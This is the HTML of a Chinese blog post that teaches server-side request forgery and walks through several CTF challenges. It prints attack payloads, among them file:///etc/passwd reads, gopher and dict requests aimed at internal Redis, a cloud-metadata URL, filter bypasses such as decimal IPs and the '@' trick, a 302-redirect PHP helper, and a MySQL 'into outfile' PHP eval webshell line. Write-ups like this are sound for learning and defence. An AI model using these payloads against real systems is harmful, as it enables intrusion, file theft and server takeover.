@@ -1,0 +1,885 @@
+  <!DOCTYPE html>
+  <html lang="zh-CN"  data-theme-mode="auto">
+  <head>
+  <meta charset="utf-8">
+  
+  
+  
+  <script>window.REIMU_CONFIG = {};window.REIMU_CONFIG.icon_font = '4552607_ex15nbittbh';window.REIMU_CONFIG.clipboard_tips = {"success":{"zh-CN":"复制成功 (*^▽^*)"},"fail":{"zh-CN":"复制失败 (ﾟ⊿ﾟ)ﾂ"},"copyright":{"enable":false,"count":50,"license_type":"by-nc-sa"}};window.REIMU_CONFIG.clipboard_tips.copyright.content = '本博客所有文章除特别声明外，均采用 BY-NC-SA 许可协议。转载请注明出处！';window.REIMU_CONFIG.code_block = {"expand":true};window.REIMU_CONFIG.base = 'https://tong-rainbow.github.io';window.REIMU_CONFIG.relative = '/';window.REIMU_CONFIG.dark_mode = {"button":true,"mode":"auto"};</script>
+  <title>
+    SSRF | Rainbow&#39;s Blog
+  </title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link rel="preload" as="style" href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic|Noto Serif SC:400,400italic,700,700italic&display=swap"><link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic|Noto Serif SC:400,400italic,700,700italic&display=swap" media="print" onload="this.media='all'">
+    <link rel="preload" href="//at.alicdn.com/t/c/font_4552607_ex15nbittbh.woff2" as="font" type="font/woff2" crossorigin="anonymous">
+    
+<link rel="stylesheet" href="/css/loader.css">
+
+    <meta name="description" content="SSRF简介： SRF（Server-Side Request Forgery：服务器端请求伪造）是一种由攻击者构造形成由服务端发起请求的一个安全漏洞。一般情况下，SSRF 攻击的目标是从外网无法访问的内部系统。  file:&#x2F;&#x2F; 读文件与源码：这是最经典的。如果在 CTF 中看到回显 file:&#x2F;&#x2F;&#x2F;etc&#x2F;passwd 成功，那必拿分。有时候还会利用 php:&#x2F;&#x2F;filter&#x2F;convert.">
+<meta property="og:type" content="article">
+<meta property="og:title" content="SSRF">
+<meta property="og:url" content="https://tong-rainbow.github.io/2026/11/30/SSRF/index.html">
+<meta property="og:site_name" content="Rainbow&#39;s Blog">
+<meta property="og:description" content="SSRF简介： SRF（Server-Side Request Forgery：服务器端请求伪造）是一种由攻击者构造形成由服务端发起请求的一个安全漏洞。一般情况下，SSRF 攻击的目标是从外网无法访问的内部系统。  file:&#x2F;&#x2F; 读文件与源码：这是最经典的。如果在 CTF 中看到回显 file:&#x2F;&#x2F;&#x2F;etc&#x2F;passwd 成功，那必拿分。有时候还会利用 php:&#x2F;&#x2F;filter&#x2F;convert.">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/SSRF/1.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/SSRF/2.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/SSRF/3.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/SSRF/4.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/SSRF/5.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/SSRF/6.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/SSRF/7.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/SSRF/8.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/SSRF/9.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/SSRF/10.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/SSRF/11.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/SSRF/12.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/SSRF/13.png">
+<meta property="article:published_time" content="2026-11-30T09:00:55.000Z">
+<meta property="article:modified_time" content="2026-12-02T04:06:14.859Z">
+<meta property="article:author" content="tong-rainbow">
+<meta property="article:tag" content="SSRF">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://tong-rainbow.github.io/images/SSRF/1.png">
+    <link rel="alternate" href="/atom.xml" title="Rainbow's Blog" type="application/atom+xml">
+    <link rel="shortcut icon" href="/favicon.png">
+  
+<link rel="stylesheet" href="/css/style.css">
+
+  <link rel="preload" as="style" onload="this.onload=null;this.rel='stylesheet'" href="https://npm.webcache.cn/photoswipe@5.4.4/dist/photoswipe.css" integrity="sha384-IfxC36XL/toUyJ939C73PcgMuRzAZuIzZxE38drsmO5p6jD7ei+Zx/1oA/0l8ysE" crossorigin="anonymous">
+      
+<link rel="stylesheet" href="https://npm.webcache.cn/@waline/client@2.15.8/dist/waline.css" integrity="sha384-vltfZtesCdl6NYVcFVcjEaIi5RpNvZe9t7fXvq8twVtcoy+Ub9QgnxUYJmwOhYCK" crossorigin="anonymous">
+
+    
+<script src="https://npm.webcache.cn/pace-js@1.2.4/pace.min.js" integrity="sha384-k6YtvFUEIuEFBdrLKJ3YAUbBki333tj1CSUisai5Cswsg9wcLNaPzsTHDswp4Az8" crossorigin="anonymous"></script>
+
+    
+<link rel="stylesheet" href="https://npm.webcache.cn/@reimujs/aos@0.1.3/dist/aos.css" integrity="sha384-GMRP93c6Hkz9JVKGAuRR3nTS7M07RwPgTFenXiosjq2VbVgvdDNcz1g6Mkj8AONa" crossorigin="anonymous">
+
+<meta name="generator" content="Hexo 7.3.0"></head>
+
+  <body>
+      <div id='loader'>
+    <div class="loading-left-bg loading-bg"></div>
+    <div class="loading-right-bg loading-bg"></div>
+    <div class="spinner-box">
+      <div class="loading-taichi rotate">
+          <svg width="150" height="150" viewBox="0 0 1024 1024" class="icon" version="1.1" xmlns="https://www.w3.org/2000/svg" shape-rendering="geometricPrecision">
+            <path d="M303.5 432A80 80 0 0 1 291.5 592A80 80 0 0 1 303.5 432z" fill="var(--red-1, #ff5252)" />
+            <path d="M512 65A447 447 0 0 1 512 959L512 929A417 417 0 0 0 512 95A417 417 0 0 0 512 929L512 959A447 447 0 0 1 512 65z 
+           M512 95A417 417 0 0 1 929 512A208.5 208.5 0 0 1 720.5 720.5L720.5 592A80 80 0 0 0 720.5 432A80 80 0 0 0 720.5 592L720.5 720.5A208.5 208.5 0 0 1 512 512A208.5 208.5 0 0 0 303.5 303.5A208.5 208.5 0 0 0 95 512A417 417 0 0 1 512 95z" fill="var(--red-1, #ff5252)" />
+          </svg>
+      </div>
+      <div class="loading-word">少女祈祷中...</div>
+    </div>
+  </div>
+  <script>
+    var time = null;
+    var loaderEl = document.getElementById('loader');
+    var startLoading = () => {
+      time = Date.now();
+      loaderEl.classList.remove("loading");
+    }
+    var hideLoader = () => {
+      document.body.style.overflow = 'auto';
+      loader.classList.add('loading');
+    };
+
+    var endLoading = () => {
+      if (!time) {
+        hideLoader();
+      } else {
+        if (Date.now() - time > 500) {
+          time = null;
+          hideLoader();
+        } else {
+          setTimeout(endLoading, 500 - (Date.now() - time));
+          time = null;
+        }
+      }
+    }
+    window.addEventListener('DOMContentLoaded', endLoading);
+    loaderEl.addEventListener('click', endLoading);
+  </script>
+<div id="copy-tooltip"></div>
+<div id="heatmap-tooltip"></div>
+
+
+    <div id="container">
+      <div id="wrap">
+        <div id="header-nav">
+  <nav id="main-nav" aria-label="Primary navigation">
+        <a class="main-nav-link-wrap" href="/">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">首页</span>
+        </a>
+        <a class="main-nav-link-wrap" href="/archives">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">归档</span>
+        </a>
+        <a class="main-nav-link-wrap" href="/about">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">关于</span>
+        </a>
+        <a class="main-nav-link-wrap" href="/friend">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">友链</span>
+        </a>
+        <a class="main-nav-link-wrap" href="/message">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">留言板</span>
+        </a>
+    <a id="main-nav-toggle" class="nav-icon" aria-label="Toggle navigation" role="button"></a>
+  </nav>
+  <nav id="sub-nav" aria-label="Secondary navigation">
+      <a id="nav-rss-link" class="nav-icon" href="/atom.xml" title="RSS 订阅" aria-label="RSS 订阅" target="_blank"></a>
+  </nav>
+</div>
+<header id="header" aria-label="Site header">
+        <picture>
+        </picture>
+          <img  fetchpriority="high" src="/images/banner.webp" alt="SSRF">
+  <div id="header-outer">
+    <div id="header-title">
+          <span id="logo">
+            <h1 data-aos="slide-up">SSRF</h1>
+          </span>
+        <h2 id="subtitle-wrap" data-aos="slide-down">
+        </h2>
+    </div>
+  </div>
+</header>
+
+        <div id="content" aria-label="Page content"  class="sidebar-right" >
+          <aside id="sidebar" aria-label="Sidebar">
+  <div class="sidebar-wrapper-container sticky">
+  <div class="sidebar-wrapper">
+    <div class="sidebar-wrap" data-aos="fade-up">
+          <div class="sidebar-toc-sidebar"><h3 class="toc-title">文章目录</h3>
+<div class="sidebar-toc-wrapper toc-div-class" >
+    <ol class="toc"><li class="toc-item toc-level-3"><a class="toc-link" href="#file-%EF%BC%9A%E6%9C%AC%E5%9C%B0%E6%96%87%E4%BB%B6%E8%AF%BB%E5%8F%96"><span class="toc-number">1.</span> <span class="toc-text">file:&#x2F;&#x2F;：本地文件读取</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#gopher-%EF%BC%9ASSRF-%E7%9A%84%E2%80%9C%E7%A5%9E%E5%99%A8%E2%80%9D"><span class="toc-number">2.</span> <span class="toc-text">gopher:&#x2F;&#x2F;：SSRF 的“神器”</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#dict-%EF%BC%9A%E7%AB%AF%E5%8F%A3%E6%8E%A2%E6%B5%8B%E4%B8%8E%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86"><span class="toc-number">3.</span> <span class="toc-text">dict:&#x2F;&#x2F;：端口探测与信息收集</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#http-s-%E4%B8%8E-ftp"><span class="toc-number">4.</span> <span class="toc-text">http(s):&#x2F;&#x2F; 与 ftp:&#x2F;&#x2F;</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%BF%AE%E6%AD%A3%E5%90%8E%E7%9A%84%E8%AF%B7%E6%B1%82"><span class="toc-number"></span> <span class="toc-text">修正后的请求</span></a>
+</div>
+</div>
+          <div class="sidebar-common-sidebar hidden"><div class="sidebar-author">
+  <img data-src="/avatar/avatar.png" data-sizes="auto" alt="tong-rainbow" class="lazyload">
+  <div class="sidebar-author-name">tong-rainbow</div>
+  <div class="sidebar-description"></div>
+</div>
+<div class="sidebar-state">
+  <div class="sidebar-state-article">
+    <div>文章</div>
+    <div class="sidebar-state-number">15</div>
+  </div>
+  <div class="sidebar-state-category">
+    <div>分类</div>
+    <div class="sidebar-state-number">1</div>
+  </div>
+  <div class="sidebar-state-tag">
+    <div>标签</div>
+    <div class="sidebar-state-number">7</div>
+  </div>
+</div>
+<div class="sidebar-social" >
+</div>
+<div class="sidebar-menu">
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/" aria-label="首页"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">首页</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/archives" aria-label="归档"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">归档</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/about" aria-label="关于"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">关于</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/friend" aria-label="友链"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">友链</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/message" aria-label="留言板"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">留言板</div>
+      </div>
+</div>
+</div>
+          <div class="sidebar-btn-wrapper" style="position:static">
+            <div class="sidebar-toc-btn current"></div>
+            <div class="sidebar-common-btn"></div>
+          </div>
+    </div>
+  </div>
+  <div class="sidebar-widget">
+  </div>
+  </div>
+</aside>
+
+          <section id="main" aria-label="Main content"><article id="post-SSRF" class="h-entry article" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-inner" data-aos="fade-up">
+    <div class="article-meta">
+      <div class="article-date">
+  <span class="article-date-link icon-calendar" data-aos="zoom-in">
+    <time datetime="2026-11-30T09:00:55.000Z" itemprop="datePublished">2026-11-30</time>
+    <time style="display: none;" id="post-update-time">2026-12-02</time>
+  </span>
+</div>
+
+    </div>
+    
+    <div class="hr-line"></div>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+        <p>SSRF简介：</p>
+<p>SRF（Server-Side Request Forgery：服务器端请求伪造）是一种由攻击者构造形成由服务端发起请求的一个安全漏洞。一般情况下，SSRF 攻击的目标是从外网无法访问的内部系统。</p>
+<ul>
+<li><p><strong><code>file://</code> 读文件与源码</strong>：<br>这是最经典的。如果在 CTF 中看到回显 <code>file:///etc/passwd</code> 成功，那必拿分。有时候还会利用 <code>php://filter/convert.base64-encode/resource=index.php</code> 来读 PHP 源码。</p>
+</li>
+<li><p><strong><code>gopher://</code> 与内网服务（Redis&#x2F;FastCGI）的联动</strong>：<br>这是高端局的常客。通过 <code>gopher://127.0.0.1:6379/_...</code> 构造一个伪造的 Redis 请求，实现写入 webshell 或定时任务反弹 shell。或者通过 <code>gopher://</code> 打 PHP-FPM，实现 RCE。**</p>
+</li>
+<li><p><strong><code>dict://</code> 探测端口与信息泄露</strong>：<br>虽然少见，但 <code>dict://127.0.0.1:6379/info</code> 可以无脑读取 Redis 的 INFO 信息，常用于快速发现内网服务。</p>
+</li>
+<li><p><strong><code>ldap://</code>、<code>http://</code> 打内网系统</strong>：<br>利用 HTTP 请求走私或恶意重定向。</p>
+</li>
+<li><h3 id="file-：本地文件读取"><a href="#file-：本地文件读取" class="headerlink" title="file://：本地文件读取"></a><code>file://</code>：本地文件读取</h3><p>最直接的协议，用于读取服务器本地文件，常用来探测系统信息或寻找源码、配置文件。</p>
+<p>text</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">file:///etc/passwd</span><br><span class="line">file:///C:/windows/win.ini</span><br></pre></td></tr></table></figure>
+
+
+
+<p><strong>注意</strong>：路径必须是绝对路径，且通常需要三个斜杠 <code>file:///</code>。如果目标存在文件包含漏洞，也常与 <code>php://filter</code> 配合读取源码。</p>
+<h3 id="gopher-：SSRF-的“神器”"><a href="#gopher-：SSRF-的“神器”" class="headerlink" title="gopher://：SSRF 的“神器”"></a><code>gopher://</code>：SSRF 的“神器”</h3><p>这是 SSRF 中最强大的协议，因为它允许你向目标 TCP 端口<strong>发送任意原始字节</strong>，从而与任何基于文本协议的内网服务（Redis、MySQL、FastCGI 等）进行交互。</p>
+<p><strong>核心格式</strong>：<code>gopher://&lt;host&gt;:&lt;port&gt;/_&lt;URL编码后的数据&gt;</code>。注意下划线 <code>_</code> 后的第一个字符会被协议“吃掉”，因此通常需要在 payload 前加一个填充字符。</p>
+<p><strong>关键编码技巧</strong>：</p>
+<ul>
+<li><p>所有数据必须进行 <strong>URL 编码</strong>。</p>
+</li>
+<li><p>换行符必须编码为 <code>%0d%0a</code>（即 <code>\r\n</code>）。</p>
+</li>
+<li><p>如果 SSRF 请求会经过<strong>二次跳转</strong>（如 302 重定向），数据需要进行<strong>双重 URL 编码</strong>，防止中间的解析器提前解码。</p>
+</li>
+<li><h3 id="dict-：端口探测与信息收集"><a href="#dict-：端口探测与信息收集" class="headerlink" title="dict://：端口探测与信息收集"></a><code>dict://</code>：端口探测与信息收集</h3><p>一个轻量级的协议，主要用于<strong>探测内网服务是否存活</strong>，或获取服务的 banner&#x2F;信息，不用于发送复杂命令。</p>
+<p>text</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">dict://127.0.0.1:6379/info    # 探测 Redis 并获取 INFO 信息</span><br><span class="line">dict://127.0.0.1:11211/stats  # 探测 Memcached 状态</span><br></pre></td></tr></table></figure>
+
+
+
+<p>它就像一个“探针”，通过响应时间和错误信息来判断端口开放情况和服务类型。</p>
+<h3 id="http-s-与-ftp"><a href="#http-s-与-ftp" class="headerlink" title="http(s):// 与 ftp://"></a><code>http(s)://</code> 与 <code>ftp://</code></h3><ul>
+<li><strong><code>http(s)://</code><strong>：最基础的协议，用于访问内网 Web 服务或</strong>云元数据接口</strong>（如 <code>http://169.254.169.254/latest/meta-data/</code>），是 SSRF 的起点。</li>
+<li>**<code>ftp://</code>**：在某些场景下可用于绕过协议限制或探测 FTP 服务，格式为 <code>ftp://user:pass@host/file</code>。</li>
+</ul>
+</li>
+</ul>
+</li>
+</ul>
+<ol>
+<li></li>
+</ol>
+<p><img src="/images/SSRF/1.png" alt="image-20261130170712659"></p>
+<?php
+error_reporting(0); // 关闭错误提示，防止报错信息泄露服务器路径等敏感信息
+highlight_file(__FILE__); // 将当前文件的源码高亮显示在页面上（通常用于CTF题目展示）
+
+$url=$_POST['url']; // 核心漏洞点：通过POST方式接收用户传入的url参数，且没有任何过滤和校验
+
+$ch=curl_init($url); // 初始化一个cURL会话，目标地址由用户完全控制
+curl_setopt($ch, CURLOPT_HEADER, 0); // 设置不返回HTTP头部信息，只返回内容(Body)
+curl_setopt($ch, CURLOPT_RETURNTRANSFER, 1); // 将curl_exec()的结果作为字符串返回，而不是直接输出
+$result=curl_exec($ch); // 执行请求，此时服务器会向用户指定的URL发起请求
+curl_close($ch); // 关闭cURL会话
+
+echo ($result); // 将请求得到的结果原样输出到页面上（这是“有回显的SSRF”，危害极大）
+?>
+
+<p>这道题很简单，但是我用bp抓包改请求改了许久</p>
+<p>注意点：</p>
+<p>GET请求与POST请求，请求头差别在POST请求中含有Content-Type(内容类型)和Content-Length(内容长度)</p>
+<p>PHP 只有在 <code>Content-Type: application/x-www-form-urlencoded</code>（或 <code>multipart/form-data</code>）时才会去解析 body 填进 <code>$_POST</code>。否则：</p>
+<ul>
+<li>body 被当成裸数据丢给 <code>php://input</code>，<code>$_POST</code> 是<strong>空数组</strong>；</li>
+<li><code>$_POST[&#39;url&#39;]</code> 不存在 → <code>$url = null</code>（<code>error_reporting(0)</code> 把 Undefined index 警告吞了，你连报错都看不到）；</li>
+<li><code>curl_init(null)</code> → 空 URL → <code>curl_exec()</code> 返回 <code>false</code>；</li>
+<li><code>echo(false)</code> 输出空字符串。</li>
+</ul>
+<p>整条链路静默失败，页面只剩 <code>highlight_file</code> 打印的源码。</p>
+<h2 id="修正后的请求"><a href="#修正后的请求" class="headerlink" title="修正后的请求"></a>修正后的请求</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">POST / HTTP/1.1</span><br><span class="line">Host: 693652ab-f166-434e-99f3-2326734fb3cf.challenge.ctf.show</span><br><span class="line">Content-Type: application/x-www-form-urlencoded</span><br><span class="line">Content-Length: 29</span><br><span class="line">Connection: close</span><br><span class="line"></span><br><span class="line">url=http://127.0.0.1/flag.php</span><br></pre></td></tr></table></figure>
+
+<p>解法2：用命令控制面板curl -X POST -d “url&#x3D;<a target="_blank" rel="noopener" href="http://127.0.0.1/flag.php">http://127.0.0.1/flag.php</a>“ <a target="_blank" rel="noopener" href="https://5e44273b-b136-4138-85bf-148282b1ff80.challenge.ctf.show/">https://5e44273b-b136-4138-85bf-148282b1ff80.challenge.ctf.show/</a></p>
+<ol start="2">
+<li></li>
+</ol>
+<p><img src="/images/SSRF/2.png" alt="image-20261130235933591"></p>
+<p><img src="/images/SSRF/3.png" alt="image-20261201000604445"></p>
+<p><code>sudo.cc</code> 最直接的特点是，它被配置为**解析到 <code>127.0.0.1</code>**（即本地回环地址）。在 SSRF 攻击中，攻击者的目标是诱使服务器向内部系统发起请求。但许多应用会过滤掉包含 <code>127.0.0.1</code>、<code>localhost</code> 等字样的 URL 以作防御。</p>
+<p>IP转数字</p>
+<p>IPv4 地址本质上是一个 <strong>32 位的二进制数</strong>，由 4 个 8 位的字节组成。格式为 <code>A.B.C.D</code>。</p>
+<p>转换成数字的公式是：<br><strong>数字 &#x3D; A × 256³ + B × 256² + C × 256¹ + D × 256⁰</strong></p>
+<p><strong>举个例子：<code>127.0.0.1</code></strong></p>
+<ul>
+<li>A &#x3D; 127, B &#x3D; 0, C &#x3D; 0, D &#x3D; <u>1</u></li>
+<li>计算：<code>127 × 16777216 + 0 + 0 + 1 = 2130706433</code></li>
+<li>所以，**<code>127.0.0.1</code> 等价于 <code>2130706433</code>**。</li>
+</ul>
+<p>在浏览器输入 <code>http://2130706433/</code>，或者在终端执行 <code>ping 2130706433</code>，网络底层都会把它解析回 <code>127.0.0.1</code>。</p>
+<p>3.使用域名解析到127.0.0.1的url来绕过</p>
+<p><a target="_blank" rel="noopener" href="http://localtest.me/">http://localtest.me/</a></p>
+<p><img src="/images/SSRF/4.png" alt="image-20261201004046634"></p>
+<p>4.限制长度</p>
+<p><img src="/images/SSRF/5.png" alt="image-20261201005305987"></p>
+<p>知识点：</p>
+<p><strong><code>127.1</code> 是 <code>127.0.0.1</code> 的简写形式</strong>。</p>
+<p>在绝大多数现代操作系统（特别是 Linux&#x2F;Unix）和底层网络库（如 <code>curl</code>）中，**<code>127.1</code> 最终会被自动解析为 <code>127.0.0.1</code>（即本机回环地址）**。</p>
+<p>parse_url</p>
+<p>以 PHP 为例，当你传入一个 URL 时：</p>
+<p>php</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">$url = &quot;http://admin:[email protected]:8080/path/to/file.php?id=1#top&quot;;</span><br><span class="line">$parsed = parse_url($url);</span><br><span class="line">print_r($parsed);</span><br></pre></td></tr></table></figure>
+
+
+
+<p>输出结果会是一个关联数组：</p>
+<p>text</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">Array</span><br><span class="line">(</span><br><span class="line">    [scheme] =&gt; http</span><br><span class="line">    [host] =&gt; example.com</span><br><span class="line">    [user] =&gt; admin</span><br><span class="line">    [pass] =&gt; 123456</span><br><span class="line">    [port] =&gt; 8080</span><br><span class="line">    [path] =&gt; /path/to/file.php</span><br><span class="line">    [query] =&gt; id=1</span><br><span class="line">    [fragment] =&gt; top</span><br><span class="line">)</span><br></pre></td></tr></table></figure>
+
+<ol start="5">
+<li></li>
+</ol>
+<p><img src="/images/SSRF/6.png" alt="image-20261201011021132"></p>
+<p>&#x2F;&#x2F; gethostbyname — 返回主机名对应的IPv4地址</p>
+<hr>
+<p>&#x2F;&#x2F; filter_var — 使用特定的过滤器过滤一个变量</p>
+<p>&#x2F;&#x2F; FILTER_VALIDATE_IP - 验证是否为有效的IP地址</p>
+<p>&#x2F;&#x2F; FILTER_FLAG_NO_PRIV_RANGE - 排除私有IP地址</p>
+<p>&#x2F;&#x2F; FILTER_FLAG_NO_RES_RANGE 排除保留IP地址 如回环地址127.0.0.1</p>
+<hr>
+<p>&#x2F;&#x2F; 在自己的服务器上创建文件 demo.php</p>
+<p>&lt;?php header(“Location: <a target="_blank" rel="noopener" href="http://127.0.0.1/flag.php">http://127.0.0.1/flag.php</a>“, true, 302);?&gt;</p>
+<hr>
+<p>&#x2F;&#x2F; FLAG</p>
+<p>url&#x3D;<a target="_blank" rel="noopener" href="http://xx.xx.xx.xx/demo.php">http://xx.xx.xx.xx/demo.php</a></p>
+<p>知识点：</p>
+<p>在 PHP 中，**<code>header()</code> 函数<strong>是一个极其基础且强大的核心函数。它的作用是</strong>向客户端（浏览器）发送原始的 HTTP 响应头（HTTP Headers）**。</p>
+<p>php</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">header(string $header, bool $replace = true, int $response_code = 0): void</span><br></pre></td></tr></table></figure>
+
+
+
+<ul>
+<li>**<code>$header</code>**：要发送的头部字符串，例如 <code>&quot;Location: http://example.com&quot;</code>。</li>
+<li>**<code>$replace</code>**：如果存在同名的头（比如有两个 <code>Location</code>），是否替换掉前一个。默认是 <code>true</code>。</li>
+<li>**<code>$response_code</code>**：强制将 HTTP 响应状态码设置为指定值（如 404、301）。</li>
+</ul>
+<p>6.白名单校验</p>
+<p><strong>使用 <code>@</code> 符号进行 URL 截断&#x2F;混淆</strong>。</p>
+<p>在 URL 标准中，<code>@</code> 符号前面的部分会被识别为<strong>用户名&#x2F;密码</strong>，后面的部分才是真正的<strong>主机地址（Host）</strong>。</p>
+<p>payload：<a target="_blank" rel="noopener" href="http://ctf.xxx@127.0.0.1/flag.php?show">http://ctf.xxx@127.0.0.1/flag.php?show</a></p>
+<p><img src="/images/SSRF/7.png" alt="image-20261201202459468"></p>
+<p>7.题目是这样一个界面，通过bp发现returl可以写入url，推断存在SSRF漏洞，经过尝试，gopher协议可用</p>
+<p><img src="/images/SSRF/8.png" alt="image-20261202113703238"></p>
+<p><img src="/images/SSRF/9.png" alt="image-20261202112845203"></p>
+<p><img src="/images/SSRF/10.png" alt="image-20261202112829620"></p>
+<p><img src="/images/SSRF/11.png" alt="image-20261202112747282"></p>
+<p><img src="/images/SSRF/12.png" alt="644FE3B421A9FA124348D1439D797641"></p>
+<p>SSRF常用的探测端口</p>
+<table>
+<thead>
+<tr>
+<th><strong>6379</strong></th>
+<th>Redis</th>
+<th>未授权访问时可写Webshell、SSH公钥或反弹Shell</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>3306</strong></td>
+<td>MySQL</td>
+<td>弱口令或未授权时可执行SQL、读写文件</td>
+</tr>
+<tr>
+<td><strong>9000</strong></td>
+<td>PHP-FPM&#x2F;FastCGI</td>
+<td>结合文件读取漏洞可导致RCE</td>
+</tr>
+</tbody></table>
+<p>注意点：</p>
+<p>select ‘&lt;?php @eval($_POST[“pass”]);?&gt;’ into outfile ‘&#x2F;var&#x2F;www&#x2F;html&#x2F;shell.php’;并不是语法强迫你一定要“紧跟”，而是为了保证<strong>字符串包裹的精准度</strong>，以及防止<strong>不可见字符</strong>捣乱，我们通常会写成严丝合缝的 <code>&#39;&lt;?php ... ?&gt;&#39;</code>。</p>
+<p>工具的使用：</p>
+<p>在Linux系统下使用Gopherus3（自动化）来进行gopher协议编写</p>
+<p><img src="/images/SSRF/13.png" alt="image-20261202114325241"></p>
+
+    </div>
+    <footer class="article-footer">
+        <a data-aos="zoom-in" href="/2026/11/30/SSRF/#comments" class="article-comment-link">
+          <span class="post-comments-count waline-comment-count" data-path="/2026/11/30/SSRF/" itemprop="commentCount"></span>
+          留言
+        </a>
+        <span data-aos="zoom-in" class="article-visitor-link">
+          <span class="waline-pageview-count" data-path="/2026/11/30/SSRF/">0</span>
+          <em class="post-meta-item-text">阅读量</em>
+        </span>
+        <a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/" title="网络安全" data-aos="zoom-in">网络安全</a>
+
+        <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item" data-aos="zoom-in"><a class="article-tag-list-link" href="/tags/SSRF/" rel="tag" title="SSRF">SSRF</a></li></ul>
+
+    </footer>
+  </div>
+    <nav id="article-nav" aria-label="Article navigation" data-aos="fade-up">
+      <div class="article-nav-link-wrap left">
+            <img data-src="/images/banner.webp" data-sizes="auto" alt="SQL实战" class="lazyload">
+        <a href="/2026/11/30/SQL%E5%AE%9E%E6%88%98/" aria-label="前一篇: SQL实战" title="前一篇: SQL实战"></a>
+        <div class="article-nav-caption">前一篇</div>
+        <h3 class="article-nav-title">
+            SQL实战
+        </h3>
+      </div>
+    <div class="article-nav-link-wrap right">
+          <img data-src="/images/banner.webp" data-sizes="auto" alt="命令执行" class="lazyload">
+      <a href="/2026/11/29/%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/" aria-label="后一篇: 命令执行"  title="后一篇: 命令执行"></a>
+      <div class="article-nav-caption">后一篇</div>
+      <h3 class="article-nav-title">
+          命令执行
+      </h3>
+    </div>
+  </nav>
+
+</article>
+
+  <section id="comments" data-aos="fade-up">
+    <div class="comment-header">
+        
+      <h2 class="comment-title">说些什么吧！</h2>
+      <div class="comment-selector">
+        <div class="comment-selector-wrap">
+            <div class="selector-item" data-selector="waline">
+              <span>waline</span>
+            </div>
+        </div>
+      </div>
+    </div>
+    <div class="comment-content">
+          <div class="comment waline-comment" data-aos="fade-up"
+            id="waline-comment">
+          </div>
+    </div>
+  </section>
+
+</section>
+        </div>
+        <footer id="footer" aria-label="Site footer">
+  <div style="width: 100%; overflow: hidden">
+    <div class="footer-line"></div>
+  </div>
